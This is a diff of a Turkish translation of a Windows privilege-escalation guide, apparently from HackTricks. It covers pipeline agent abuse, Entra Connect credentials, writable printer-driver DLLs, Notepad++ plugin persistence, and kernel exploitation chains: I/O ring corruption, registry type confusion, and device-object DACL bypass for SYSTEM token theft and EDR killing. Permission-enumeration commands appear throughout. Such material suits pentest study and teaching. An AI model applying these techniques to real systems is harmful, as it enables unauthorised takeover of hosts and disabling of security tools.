+Azure DevOps Server veya Azure Pipelines projesinde, bir işlem hattı **oluşturma veya düzenleme** iznini, onu **kuyruğa alma** ve seçilen aracı havuzunu kullanma izninden ayırın; [Microsoft, işlem hattı izinlerini](https://learn.microsoft.com/en-us/azure/devops/pipelines/policies/permissions?view=azure-devops) ve [havuz yetkilendirmesini](https://learn.microsoft.com/en-us/azure/devops/pipelines/agents/pools-queues?view=azure-devops) ayrı ayrı belgeliyor. Daha düşük ayrıcalıklı bir hesap bir betik adımı gönderebiliyor ve bu işlem hattını şirket içinde barındırılan bir Windows aracısında çalıştırabiliyorsa, adım [aracı için yapılandırılmış işletim sistemi hesabı](https://learn.microsoft.com/azure/devops/pipelines/agents/agents) olarak yürütülür. Kullanıcılar arası veya SYSTEM düzeyine geçiş iddiasında bulunmadan önce işlem hattını, dal/kaynak kısıtlamalarını, yetkilendirilmiş havuzu, çalıştırılabilir işi ve aracı hizmeti kimliğini doğrulayın. Yüklü bir aracı, proje rolü veya depo yazma izni tek başına yalnızca bir ipucudur; pasif envanter çıkarma sırasında derleme başlatmadan izinleri ve yerel hizmet meta verilerini inceleyin.
 
-#### Microsoft Entra Connect Sync kimlik bilgileri
+#### <span class="translation-source-anchor" id="microsoft-entra-connect-sync-credentials"></span>Microsoft Entra Connect Sync kimlik bilgileri
 
-[Microsoft,](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions) eşitleme hizmetini çalıştıran ve SQL veritabanına erişen **ADSync hizmet hesabı** ile dizin izinleri yapılandırılmış eşitleme özelliklerine bağlı olan **AD DS connector hesabını** birbirinden ayırır. Connector kimlik bilgileri bu veritabanında şifrelenmiş olarak saklanır; anahtar malzemesi ise [ADSync hizmet hesabı altında DPAPI ile korunur](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account). Yüklü bir eşitleme hizmeti, yerel yönetici izlenimi veren bir grup veya veritabanının görünür olması tek başına çözülebilir bir kimlik bilgisini ya da domain ayrıcalığı yükseltmesini kanıtlamaz. Gerçek veritabanı okuma haklarını, hizmet hesabı/anahtar erişimini, kurulum ve SQL düzenini, yapılandırılmış connector kimliğini ve bu kimliğin etkin AD ayrıcalıklarını ayrı ayrı inceleyin. Rutin enumeration yalnızca hizmet ve erişim metadata'sını göstermeli; saklanan sırları sorgulamamalı veya yazdırmamalıdır.
+[Microsoft, eşitleme hizmetini çalıştıran ve SQL veritabanına erişen](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/reference-connect-accounts-permissions) **ADSync hizmet hesabı** ile dizin izinleri yapılandırılan eşitleme özelliklerine bağlı olan **AD DS bağlayıcı hesabını** birbirinden ayırır. Bağlayıcı kimlik bilgileri bu veritabanında şifrelenmiş olarak saklanır; anahtar materyali [ADSync hizmet hesabı altında DPAPI tarafından korunur](https://learn.microsoft.com/en-us/entra/identity/hybrid/connect/concept-adsync-service-account). Yüklü bir eşitleme hizmeti, yerel yönetici izlenimi veren bir grup veya veritabanını görebilmek tek başına çözülebilir bir kimlik bilgisini ya da etki alanı ayrıcalık yükseltmesini kanıtlamaz. Gerçek veritabanı okuma izinlerini, hizmet hesabı/anahtar erişimini, kurulum ve SQL düzenini, yapılandırılmış bağlayıcı kimliğini ve bu kimliğin etkin AD ayrıcalıklarını ayrı ayrı inceleyin. Rutin envanter çıkarma yalnızca hizmet ve erişim meta verilerini göstermeli; saklanan gizli bilgileri sorgulamamalı veya yazdırmamalıdır.
 
-#### Yazıcı sürücüsü destek DLL izinleri
+#### <span class="translation-source-anchor" id="printer-driver-support-dll-permissions"></span>Yazıcı sürücüsü destek DLL'lerinin izinleri
 
-Yüklü bir yazıcı sürücüsü, destek DLL'lerini `C:\ProgramData` altında tutabilir ve bunları daha ayrıcalıklı bir yazdırma işleminde yükleyebilir. Yazıcı WMI enumeration engellense bile üst dizinler ve reparse point'ler dâhil, sürücünün tam dizinini ve DLL ACL'lerini inceleyin. [Ricoh yazıcı sürücüsü sorunu CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1) için bildirilen yol `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz` idi; [ilk açıklama](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/), DLL'lerin `PrintIsolationHost.exe` tarafından yüklenmesini anlatıyor. Yazılabilir bir ACL yalnızca bir ipucudur: engelleme girişleri sonrasında geçerli yazma erişimini, ilgili sürücünün yüklü olduğunu ve dosyayı ayrıcalıklı bir kimlikle yüklediğini, ayrıca üreticinin güncel sürücüsünün veya güvenlik programının kurulumdaki sorunu giderip gidermediğini doğrulayın. Yalnızca dizin adına veya sürücü sürümüne bakarak güvenlik açığı olduğu sonucuna varmayın.
+Yüklü bir yazıcı sürücüsü destek DLL'lerini `C:\ProgramData` altında tutabilir ve bunları daha ayrıcalıklı bir yazdırma işleminde yükleyebilir. Yazıcı WMI envanter sorgusu engellense bile üst dizinler ve yeniden ayrıştırma noktaları dahil olmak üzere sürücü dizini ve DLL ACL'lerini inceleyin. [Ricoh yazıcı sürücüsü sorunu CVE-2019-19363](https://www.ricoh.com/info/2020/0122_1) için bildirilen yol şuydu: `C:\ProgramData\RICOH_DRV\<driver>\_common\dlz`; [orijinal açıklama](https://www.pentagrid.ch/de/blog/local-privilege-escalation-in-ricoh-printer-drivers-for-windows-cve-2019-19363/), DLL'lerin `PrintIsolationHost.exe` tarafından yüklenmesini anlatıyor. Yazılabilir bir ACL yalnızca bir ipucudur: reddetme girdilerinden sonra etkili yazma erişimini, ilgili sürücünün kurulu olup olmadığını ve dosyayı ayrıcalıklı bir kimlikle yükleyip yüklemediğini ve satıcının güncel sürücüsünün ya da güvenlik programının bu sorunu giderip gidermediğini doğrulayın. Yalnızca dizin adına veya sürümüne bakarak sürücünün savunmasız olduğu sonucuna varmayın.
 
-### Yazma İzinleri
+### <span class="translation-source-anchor" id="write-permissions"></span>Yazma İzinleri
 
-Bir yapılandırma dosyasını değiştirerek özel bir dosyayı okuyup okuyamayacağınızı ya da bir Administrator hesabı tarafından çalıştırılacak bir binary'yi (`schedtasks`) değiştirip değiştiremeyeceğinizi kontrol edin.
+Bazı özel dosyaları okumak için bir yapılandırma dosyasını değiştirip değiştiremeyeceğinizi veya Yönetici hesabıyla yürütülecek bir ikili dosyayı değiştirip değiştiremeyeceğinizi kontrol edin (schedtasks).
 
-Sistemdeki zayıf klasör/dosya izinlerini bulmanın bir yolu şudur:
+Sistemde zayıf klasör/dosya izinlerini bulmanın bir yolu şunu yapmaktır:
 
 ```bash
 accesschk.exe /accepteula
@@ -1049,27 +1050,27 @@ Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Ac
 Get-ChildItem 'C:\Program Files\*','C:\Program Files (x86)\*' | % { try { Get-Acl $_ -EA SilentlyContinue | Where {($_.Access|select -ExpandProperty IdentityReference) -match 'BUILTIN\Users'} } catch {}}
 ```
 
-### Notepad++ plugin autoload kalıcılığı/çalıştırma
+### <span class="translation-source-anchor" id="notepad-plugin-autoload-persistenceexecution"></span>Notepad++ eklentilerinin otomatik yüklenmesi yoluyla kalıcılık/yürütme
 
-Notepad++ `plugins` alt klasörlerindeki tüm plugin DLL dosyalarını otomatik yükler. Yazılabilir bir portable/kopya kurulum varsa, kötü amaçlı bir plugin bırakmak her başlatmada `notepad++.exe` içinde otomatik kod çalıştırılmasını sağlar (`DllMain` ve plugin callback'leri dahil).
+Notepad++, `plugins` alt klasörlerindeki tüm eklenti DLL'lerini otomatik olarak yükler. Yazılabilir taşınabilir bir kurulum/kopya varsa, kötü amaçlı bir eklentiyi bırakmak her başlatmada ( `notepad++.exe` içinde; `DllMain` ve eklenti geri çağrıları dahil) kodun otomatik olarak yürütülmesini sağlar.
 
 {{#ref}}
 notepad-plus-plus-plugin-autoload-persistence.md
 {{#endref}}
 
-### Başlangıçta çalıştırma
+### <span class="translation-source-anchor" id="run-at-startup"></span>Başlangıçta çalıştırma
 
-**Farklı bir kullanıcı tarafından çalıştırılacak bir registry veya binary dosyasının üzerine yazıp yazamayacağınızı kontrol edin.**\
-**Yetkileri yükseltmek için ilgi çekici autoruns konumları** hakkında daha fazla bilgi edinmek için **aşağıdaki sayfayı** **okuyun**:
+**Başka bir kullanıcı tarafından yürütülecek bir kayıt defteri girdisinin veya ikili dosyanın üzerine yazıp yazamayacağınızı kontrol edin.**\
+Ayrıcalıkları yükseltmek için ilgi çekici **otomatik başlatma konumları** hakkında daha fazla bilgi edinmek için **aşağıdaki sayfayı** **okuyun** :
 
 
 {{#ref}}
 privilege-escalation-with-autorun-binaries.md
 {{#endref}}
 
-### Sürücüler
+### <span class="translation-source-anchor" id="drivers"></span>Sürücüler
 
-Olası **üçüncü taraflara ait şüpheli/açığı olan** sürücüleri arayın.
+Olası **üçüncü taraf, şüpheli/savunmasız** sürücüleri arayın
 
 ```bash
 driverquery
@@ -1077,7 +1078,7 @@ driverquery.exe /fo table
 driverquery /SI
 ```
 
-Bir driver keyfi kernel read/write primitive'i sunuyorsa (kötü tasarlanmış IOCTL handler'larında sık görülür), doğrudan kernel memory'den bir SYSTEM token çalarak yetki yükseltebilirsiniz.<sup>[[13]](#references)</sup> Adım adım tekniği burada görebilirsiniz:
+Bir sürücü, çekirdekte keyfi okuma/yazma olanağı (kötü tasarlanmış IOCTL işleyicilerinde sık görülür) sunuyorsa, doğrudan çekirdek belleğinden bir SYSTEM belirtecini çalarak ayrıcalıklarınızı yükseltebilirsiniz.<sup>[[13]](#references)</sup> Adım adım tekniği burada görebilirsiniz:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
@@ -1091,15 +1092,15 @@ windows-kernel-rootkits-and-dkom.md
 kernel-mode-file-access-check-bypass.md
 {{#endref}}
 
-Windows kernel exploitation ile ilgili materyaller:
+Windows çekirdeğinden yararlanmayla ilgili materyaller:
 
-User tarafından yazılabilir read/write register'ları olan bir kernel-mode ring-buffer örneği için [USB MIDI looped-streaming variant](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming) bölümüne bakın.
+Kullanıcı tarafından yazılabilir okuma/yazma kayıtlarına sahip çekirdek modu halka arabellek örneği için [USB MIDI döngülü akış varyantına](../../binary-exploitation/array-indexing.md#kernel-driver-variant-usb-midi-looped-streaming) bakın.
 
 {{#ref}}
 ../../binary-exploitation/windows-kernel-type-confusion-to-npfs-arbitrary-rw.md
 {{#endref}}
 
-Açığa sahip çağrının saldırganın kontrolündeki bir Object Manager path'ini açtığı race-condition hatalarında, aramayı kasıtlı olarak yavaşlatmak (maksimum uzunlukta bileşenler veya derin directory zincirleri kullanarak) zaman aralığını mikrosaniyelerden onlarca mikrosaniyeye çıkarabilir:
+Savunmasız çağrının saldırganın denetimindeki bir Object Manager yolunu açtığı yarış durumu hatalarında, aramayı bilerek yavaşlatmak (maksimum uzunlukta bileşenler veya derin dizin zincirleri kullanarak) bu süreyi mikrosaniyelerden onlarca mikrosaniyeye çıkarabilir:
 
 {{#ref}}
 kernel-race-condition-object-manager-slowdown.md
@@ -1113,19 +1114,19 @@ kernel-race-condition-object-manager-slowdown.md
 ../../binary-exploitation/windows-kernel-exploitation/usb-midi-packet-size-pool-overflow.md
 {{#endref}}
 
-#### Cancel-safe queue UAF'leri, paged-pool bilgi sızıntıları ve I/O ring pivot'ları
+#### <span class="translation-source-anchor" id="cancel-safe-queue-uafs-paged-pool-disclosures-and-io-ring-pivots"></span>İptal güvenli kuyruklardaki UAF'ler, sayfalanmış havuz ifşaları ve I/O ring yön değiştirmeleri
 
-Bazı Windows kernel LPE zincirleri, tek başlarına zayıf olan iki bug'dan oluşturulabilir: queue lock hâlâ tutulurken bir request/CBD'yi serbest bırakan **cancel-safe queue lifetime race** ve `RtlCopyToUser` sırasında serbest bırakılmış bir paged-pool allocation'dan veri sızdıran **kopyalama öncesi lock bırakma** açığı.<sup>[[29]](#references)</sup>
+Bazı Windows çekirdek LPE zincirleri, tek başlarına zayıf olan iki hatadan oluşturulabilir: kuyruk kilidi hâlâ tutulurken bir isteği/CBD'yi serbest bırakan **iptal güvenli kuyruk yaşam süresi yarışı** ve `RtlCopyToUser` sırasında serbest bırakılmış sayfalanmış havuz tahsisini açığa çıkaran **kopyalamadan önce kilidin bırakılması** .<sup>[[29]](#references)</sup>
 
-Denetim ve exploitation notları:
+Denetim ve istismar notları:
 
-- **Kilit altında serbest bırakma + sonrasında iptal**: Başarı yolunun **Acquire -> CompleteRequest/free -> Release**, iptal yolunun ise **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo** yaptığı durumları arayın. Başarı yolu CBDQ/CSQ lock'unu bırakmadan önce `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` çağrısına ulaşırsa, `NtCancelIoFileEx -> IopCsqCancelRoutine` içinde engellenmiş bir thread daha sonra devam edip serbest bırakılmış bir `PFLT_CALLBACK_DATA`'yı driver'ın remove callback'ine aktarabilir.
-- Serbest bırakılan queue object'ini aynı boyutta, saldırganın kontrolündeki bir paged-pool allocation ile **yeniden kullanıma alın**. `NPFS` Data Queue Entries kullanışlıdır; çünkü payload ve boyutu kontrol edilebilir, ayrıca sonradan pipe read/peek işlemleriyle incelenebilir. Serbest bırakılan object list link'leri içeriyorsa bunları **user memory'deki sahte request node'larından oluşan döngüsel bir listeyle** üzerine yazın; böylece driver, orijinal liste başında sonlanmak yerine saldırganın tanımladığı request structure'larını tekrar tekrar işler.
-- **Öngörülebilir bir write'ı yükseltin**: Sahte request, bookkeeping write'larının kullandığı iç içe bir context pointer'ı (timestamps / QPC / refcount'a komşu alanlar) yönlendiriyorsa, **adresi kontrol edilebilen ancak değeri kontrol edilemeyen** bir kernel write elde edebilirsiniz. Bu durumda son bir code/data pointer'ı yerine spray edilmiş bir pool object'in **length/size** alanını hedefleyin, ardından bozulan object bir **sınır dışı paged-pool read** sağlayana kadar spray'i tarayın.
-- **Race ile açığa çıkarılabilen veri örüntüsü**: `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` yapan her syscall güçlü bir adaydır. Saldırgan kopyalanan buffer'ı büyütebiliyorsa (örneğin serializer'ın son allocation boyutunu artıran çok sayıda liste/resource girdisi ekleyerek) güvenilirlik artar; çünkü daha uzun kopyalama, sistemi çökertmeden değiştirme aralığını genişletir.
-- **Pointer bakımından zengin yeniden doldurma hedefleri**: Windows **I/O ring** registered-buffer array'leri, paged-pool boyutları saldırgan tarafından kontrol edilebildiği (`8 * regBufferCnt`) ve her öğe bir `_IOP_MC_BUFFER_ENTRY` kernel pointer'ı olduğu için mükemmel bilgi sızdırma hedefleridir. Bu array'lerden birini sızdırın, çevresindeki `IORING_OBJECT`'i bulun, ardından **`RegBuffers`** ve **`RegBuffersCount`** değerlerini bozarak sonraki I/O ring işlemlerinin saldırganın oluşturduğu girdileri kullanmasını ve keyfi kernel read/write sağlamasını sağlayın. Kullanılabilir tek write sabit bir byte veriyorsa (örneğin `KUSER_SHARED_DATA+0x14` üzerinden), `0x0101010101010101` gibi tekrarlanan byte'lardan oluşan bir user pointer oluşturmak için **hizalanmamış, çakışan write'lar** kullanın; pointer'ı `VirtualAlloc` ile map edip sahte registered-buffer array'ini oraya yerleştirin.<sup>[[30]](#references)</sup>
+- **Kilit altında serbest bırakma + ardından iptal**: başarı yolunun **Acquire -> CompleteRequest/free -> Release** işlemlerini, iptal yolunun ise **Acquire -> RemoveIo(stale pointer) -> Release -> CompleteCanceledIo** işlemlerini yaptığı durumları arayın. Başarı yolu, CBDQ/CSQ kilidini bırakmadan önce `FltCompletePendedPreOperation` / `FltpFreeIrpCtrl` noktasına ulaşırsa, `NtCancelIoFileEx -> IopCsqCancelRoutine` içinde engellenmiş bir iş parçacığı daha sonra devam edip serbest bırakılmış bir `PFLT_CALLBACK_DATA` nesnesini sürücünün kaldırma geri çağrısına geçirebilir.
+- Serbest bırakılan kuyruk nesnesini aynı boyutta, saldırganın denetimindeki bir sayfalanmış havuz tahsisiyle **yeniden tahsis edin** . `NPFS` Veri Kuyruğu Girdileri kullanışlıdır; yük ve boyut denetlenebilir, ayrıca bunları daha sonra pipe okuma/peek işlemleriyle yoklayabilirsiniz. Serbest bırakılan nesne liste bağlantıları içeriyorsa, sürücünün özgün liste başında durması yerine saldırganın tanımladığı istek yapılarını tekrar tekrar işlemesi için bu bağlantıları **kullanıcı belleğindeki sahte istek düğümlerinden oluşan döngüsel bir listeyle** üzerine yazın.
+- **Öngörülebilir bir yazmayı geliştirin**: sahte istek, muhasebe yazmalarında kullanılan iç içe bağlam işaretçisini (zaman damgaları / QPC / başvuru sayacı yakını alanları) başka yere yönlendirirse, **adresi denetlenebilir ancak değeri denetlenemeyen** bir çekirdek yazması elde edebilirsiniz. Bu durumda, son bir kod/veri işaretçisi yerine püskürtülmüş bir havuz nesnesinin **length/size** alanını hedefleyin; ardından bozulmuş nesne **sınır dışı sayfalanmış havuz okuması** sağlayana kadar püskürtmeyi numaralandırın.
+- **Yarışılabilir ifşa örüntüsü**: `ptr = obj->Buffer; unlock(obj); RtlCopyToUser(dst, ptr, size)` işlemini yapan her sistem çağrısı güçlü bir adaydır. Saldırgan kopyalanan arabelleği büyütebildiğinde güvenilirlik artar (örneğin serileştiricinin son ayırma boyutunu artıran çok sayıda liste/kaynak girdisi ekleyerek); çünkü daha uzun kopyalama, makinenin çökmesine yol açmadan değiştirme penceresini genişletir.
+- **İşaretçi bakımından zengin doldurma hedefleri**: Windows **I/O ring** kayıtlı arabellek dizileri, sayfalanmış havuz boyutları saldırgan tarafından denetlenebildiği (`8 * regBufferCnt`) ve her öğe bir `_IOP_MC_BUFFER_ENTRY` çekirdek işaretçisi olduğu için mükemmel ifşa hedefleridir. Bu dizilerden birini sızdırın, çevresindeki `IORING_OBJECT` yapısını kurtarın, ardından **`RegBuffers`** ve **`RegBuffersCount`** değerlerini bozun; böylece sonraki I/O ring işlemleri saldırganın sahte girdilerini kullanarak rastgele çekirdek okuma/yazma olanağı sağlar. Kullanılabilir tek yazma işlemi sabit bir bayt veriyorsa (örneğin `KUSER_SHARED_DATA+0x14` üzerinden), `0x0101010101010101` gibi yinelenen baytlardan oluşan bir kullanıcı işaretçisi oluşturmak için **örtüşen hizasız yazmalar** kullanın, bunu `VirtualAlloc` ile eşleyin, ve sahte kayıtlı arabellek dizisini buraya yerleştirin.<sup>[[30]](#references)</sup>
 
-Yararlı debugging göstergeleri:
+Yararlı hata ayıklama göstergeleri:
 
 ```text
 NtCancelIoFileEx -> IopCsqCancelRoutine -> <driver>!RemoveIo
@@ -1134,33 +1135,33 @@ RtlCopyToUser after releasing the object lock
 ExAllocatePool2(..., 8 * regBufferCnt, 'BRrI')-style variable-sized pointer arrays
 ```
 
-Bozuk I/O ring'den arbitrary kernel read/write elde ettikten sonra, standart post-primitive workflow'u kullanarak bir SYSTEM token çalın:
+Bozulmuş I/O ring üzerinden rastgele çekirdek okuma/yazma elde ettiğinizde, standart ilkel sonrası iş akışını kullanarak SYSTEM belirtecini çalın:
 
 {{#ref}}
 arbitrary-kernel-rw-token-theft.md
 {{#endref}}
 
-#### Registry hive memory corruption primitives
+#### <span class="translation-source-anchor" id="registry-hive-memory-corruption-primitives"></span>Kayıt defteri kovanı belleği bozulması ilkelleri
 
-Modern hive zafiyetleri, deterministik bellek düzenleri oluşturmanıza, yazılabilir HKLM/HKU alt anahtarlarını kötüye kullanmanıza ve metadata corruption'ı özel bir driver olmadan kernel paged-pool overflow'larına dönüştürmenize olanak tanır. Zincirin tamamını burada öğrenin:
+Modern kovan güvenlik açıkları, özel bir sürücü olmadan belirleyici bellek yerleşimleri düzenlemenize, yazılabilir HKLM/HKU alt anahtarlarından yararlanmanıza ve meta veri bozulmasını çekirdek sayfalanmış havuz taşmalarına dönüştürmenize olanak tanır. Tüm zinciri burada öğrenin:
 
 {{#ref}}
 windows-registry-hive-exploitation.md
 {{#endref}}
 
-#### Saldırgan denetimindeki path'lerden kaynaklanan `RtlQueryRegistryValues` direct-mode type confusion
+#### <span class="translation-source-anchor" id="rtlqueryregistryvalues-direct-mode-type-confusion-from-attacker-controlled-paths"></span>Saldırgan denetimindeki yollar üzerinden `RtlQueryRegistryValues` doğrudan mod türü karışıklığı
 
-Bazı driver'lar userland'den bir registry path kabul eder, bunun geçerli bir UTF-16 string olduğunu doğrulamakla yetinir ve ardından `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` çağrısını `int readValue` gibi bir stack scalar'a yönelik `RTL_QUERY_REGISTRY_DIRECT` ile yapar. `RTL_QUERY_REGISTRY_TYPECHECK` yoksa `EntryContext`, geliştiricinin beklediği türe göre değil, registry'deki **gerçek** türe göre yorumlanır.
+Bazı sürücüler kullanıcı alanından bir kayıt defteri yolu kabul eder, yalnızca yolun geçerli bir UTF-16 dizesi olduğunu doğrular ve ardından `RtlQueryRegistryValues(RTL_REGISTRY_ABSOLUTE, userPath, ...)` işlevini `RTL_QUERY_REGISTRY_DIRECT` ile `int readValue` gibi bir yığın skalerine çağırır. `RTL_QUERY_REGISTRY_TYPECHECK` eksikse, `EntryContext` geliştiricinin beklediği türe göre değil, kayıt defterindeki **gerçek** türe göre yorumlanır.
 
-Bu, iki kullanışlı primitive oluşturur:<sup>[[24]](#references)[[25]](#references)</sup>
+Bu, işe yarar iki ilkel oluşturur:<sup>[[24]](#references)[[25]](#references)</sup>
 
-- **Confused deputy / oracle**: Kullanıcının denetimindeki mutlak bir `\Registry\...` path'i, driver'ın saldırganın seçtiği anahtarları sorgulamasına, dönüş kodları/loglar üzerinden anahtarların varlığını sızdırmasına ve bazen çağıranın doğrudan erişemediği değerleri okumasına olanak tanır.
-- **Kernel memory corruption**: `&readValue` gibi bir scalar hedef, registry value türüne bağlı olarak `REG_QWORD`, `UNICODE_STRING` veya boyutlandırılmış bir binary buffer olarak type confusion'a uğrar.
+- **Kandırılmış aracı / oracle**: kullanıcı denetimindeki mutlak bir `\Registry\...` yolu, sürücünün saldırganın seçtiği anahtarları sorgulamasına, dönüş kodları/günlükler üzerinden varlıklarını sızdırmasına ve bazen çağıranın doğrudan erişemediği değerleri okumasına olanak tanır.
+- **Çekirdek belleği bozulması**: `&readValue` gibi bir skaler hedef, kayıt defteri değeri türüne bağlı olarak `REG_QWORD`, `UNICODE_STRING` veya boyutlandırılmış ikili arabellek gibi yorumlanarak tür karışıklığına uğrar.
 
-Pratik exploitation notları:
+Uygulamaya yönelik istismar notları:
 
-- **Windows 8+ mitigation**: Sorgu, `RTL_QUERY_REGISTRY_DIRECT` ile ancak `RTL_QUERY_REGISTRY_TYPECHECK` olmadan bir **untrusted hive**'a ulaşırsa kernel çağıranları `KERNEL_SECURITY_CHECK_FAILURE (0x139)` ile çöker. Exploitability'yi korumak için değerleri `HKCU` altında hazırlamak yerine **trusted system hive'lar içindeki saldırgan tarafından yazılabilir anahtarları** arayın.
-- **Trusted-hive staging**: Yazılabilir `\Registry\Machine` alt anahtarlarını listelemek için NtObjectManager kullanın ve sandbox'lı bağlamlardan erişilebilen anahtarları bulmak için taramayı çoğaltılmış bir **low-integrity** token ile yeniden çalıştırın:<sup>[[26]](#references)</sup>
+- **Windows 8 ve üzerindeki azaltım**: sorgu `RTL_QUERY_REGISTRY_DIRECT` ile ancak `RTL_QUERY_REGISTRY_TYPECHECK` olmadan bir **güvenilmeyen kovana** erişirse, çekirdek çağrıları `KERNEL_SECURITY_CHECK_FAILURE (0x139)` ile çöker. İstismar edilebilirliği korumak için değerleri `HKCU` altında hazırlamak yerine **güvenilir sistem kovanlarının içindeki saldırgan tarafından yazılabilir anahtarları** arayın.
+- **Güvenilir kovanda hazırlama**: `\Registry\Machine` altındaki yazılabilir alt anahtarları sıralamak için NtObjectManager'ı kullanın ve korumalı alan bağlamlarından erişilebilen anahtarları bulmak üzere taramayı çoğaltılmış bir **düşük bütünlük düzeyli** belirteçle yeniden çalıştırın:<sup>[[26]](#references)</sup>
 
 ```powershell
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue
@@ -1168,25 +1169,25 @@ $token = Get-NtToken -Primary -Duplicate -IntegrityLevel Low
 Get-AccessibleKey \Registry\Machine -Recurse -Access SetValue -Token $token
 ```
 
-- **`REG_QWORD`**: 4 baytlık bir `int` değişkenine doğrudan 8 bayt yazılması, bitişik stack verilerini bozar ve yakındaki bir callback/function pointer'ı kısmen üzerine yazabilir.
-- **`REG_SZ` / `REG_EXPAND_SZ`**: direct mode, `EntryContext`'in bir `UNICODE_STRING`'i göstermesini bekler. Kod önce saldırganın kontrolündeki bir `REG_DWORD` değerini stack scalar'a yükleyip ardından aynı buffer'ı string okuması için yeniden kullanırsa saldırgan `Length`/`MaximumLength` değerlerini kontrol eder ve `Buffer` pointer'ını kısmen etkileyerek kısmen kontrol edilen bir kernel write elde eder.
-- **`REG_BINARY`**: Büyük binary veriler için direct mode, `EntryContext`'teki ilk `LONG` değerini işaretli bir buffer boyutu olarak ele alır. Önceki bir `REG_DWORD` okuması, yeniden kullanılan scalar'da saldırganın kontrol ettiği **negatif** bir değer bırakırsa sonraki `REG_BINARY` sorgusu saldırganın baytlarını doğrudan bitişik stack slot'larının üzerine kopyalar. Bu, genellikle callback-pointer'ın tamamının üzerine yazmak için en kolay yoldur.
+- **`REG_QWORD`**: 4 baytlık bir `int` değişkenine yapılan 8 baytlık doğrudan yazma, bitişik yığın verilerini bozar ve yakındaki bir geri çağırma/işlev işaretçisinin üzerine kısmen yazabilir.
+- **`REG_SZ` / `REG_EXPAND_SZ`**: doğrudan mod, `EntryContext` değerinin bir `UNICODE_STRING` işaret etmesini bekler. Kod önce saldırgan denetimindeki bir `REG_DWORD` değerini yığın skalerine yükler ve ardından aynı arabelleği bir dize okuması için yeniden kullanırsa, saldırgan `Length`/`MaximumLength` değerlerini denetler ve `Buffer` işaretçisini kısmen etkileyerek kısmen denetimli bir çekirdek yazması elde eder.
+- **`REG_BINARY`**: büyük ikili verilerde doğrudan mod, `EntryContext` konumundaki ilk `LONG` değerini işaretli arabellek boyutu olarak ele alır. Önceki bir `REG_DWORD` okuması, yeniden kullanılan skaler değişkende saldırganın kontrolündeki **negatif** bir değer bırakırsa, sonraki `REG_BINARY` sorgusu saldırganın baytlarını doğrudan bitişik yığın yuvalarına kopyalar; bu da çoğu zaman geri çağırma işaretçisinin tamamını üzerine yazmanın en kolay yoludur.
 
-Güçlü bir hunting pattern: **yeniden başlatılmadan aynı stack variable'a yapılan farklı türlerdeki registry read işlemleri**. `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, yeniden kullanılan `EntryContext` pointer'ları ve ilk registry read'in ikinci read'in yapılıp yapılmayacağını belirlediği kod yolları için grep yapın.
+Etkili bir arama kalıbı: **aynı yığın değişkenine yeniden başlatmadan farklı türlerde kayıt defteri okumaları yapmak**. `RTL_REGISTRY_ABSOLUTE`, `RTL_QUERY_REGISTRY_DIRECT`, yeniden kullanılan `EntryContext` işaretçileri ve ilk kayıt defteri okumasının ikinci okumanın yapılıp yapılmayacağını belirlediği kod yolları için arama yapın.
 
-#### Device object'lerde FILE_DEVICE_SECURE_OPEN olmamasından yararlanma (LPE + EDR kill)
+#### <span class="translation-source-anchor" id="abusing-missing-file_device_secure_open-on-device-objects-lpe--edr-kill"></span>Aygıt nesnelerinde FILE_DEVICE_SECURE_OPEN eksikliğini kötüye kullanma (LPE + EDR'yi devre dışı bırakma)
 
-Bazı imzalı üçüncü taraf driver'lar, IoCreateDeviceSecure kullanarak güçlü bir SDDL ile device object oluşturur ancak DeviceCharacteristics içinde FILE_DEVICE_SECURE_OPEN ayarlamayı unutur. Bu flag olmadığında, device fazladan bir bileşen içeren bir path üzerinden açılırken güvenli DACL uygulanmaz; böylece ayrıcalıksız herhangi bir kullanıcı aşağıdaki gibi bir namespace path kullanarak handle alabilir:<sup>[[14]](#references)</sup>
+Bazı imzalı üçüncü taraf sürücüler, IoCreateDeviceSecure ile güçlü bir SDDL kullanarak aygıt nesneleri oluşturur ancak DeviceCharacteristics içinde FILE_DEVICE_SECURE_OPEN bayrağını ayarlamayı unutur. Bu bayrak olmadığında aygıt, ek bir bileşen içeren bir yol üzerinden açılırken güvenli DACL uygulanmaz; böylece ayrıcalıksız herhangi bir kullanıcı aşağıdaki gibi bir ad alanı yolu kullanarak tanıtıcı alabilir:<sup>[[14]](#references)</sup>
 
-- \\ .\\DeviceName\\anything
-- \\ .\\amsdk\\anyfile (gerçek dünyadaki bir vakadan)
+- \\ .\\DeviceName\\aherhangi bir şey
+- \\ .\\amsdk\\anyfile (gerçek dünyadan bir örnek)
 
-Kullanıcı device'ı açabildiğinde, driver'ın sunduğu ayrıcalıklı IOCTL'ler LPE ve tampering için kötüye kullanılabilir. Gerçek dünyada gözlemlenen örnek yetenekler:
-- İstenilen process'lere tam erişimli handle'lar döndürme (token theft / DuplicateTokenEx/CreateProcessAsUser aracılığıyla SYSTEM shell).
-- Kısıtlamasız raw disk read/write (offline tampering, boot-time persistence hileleri).
-- Protected Process/Light (PP/PPL) dahil istenilen process'leri sonlandırma; böylece kullanıcı alanından kernel aracılığıyla AV/EDR kill işlemi yapma.
+Kullanıcı aygıtı açabildiğinde, sürücünün sunduğu ayrıcalıklı IOCTL'ler LPE ve kurcalama amacıyla kötüye kullanılabilir. Gerçek dünyada gözlemlenen yeteneklere örnekler:
+- Herhangi bir süreç için tam erişimli tanıtıcılar döndürme (belirteç hırsızlığı / DuplicateTokenEx/CreateProcessAsUser aracılığıyla SYSTEM kabuğu).
+- Sınırsız ham disk okuma/yazma (çevrimdışı kurcalama, önyükleme zamanı kalıcılık hileleri).
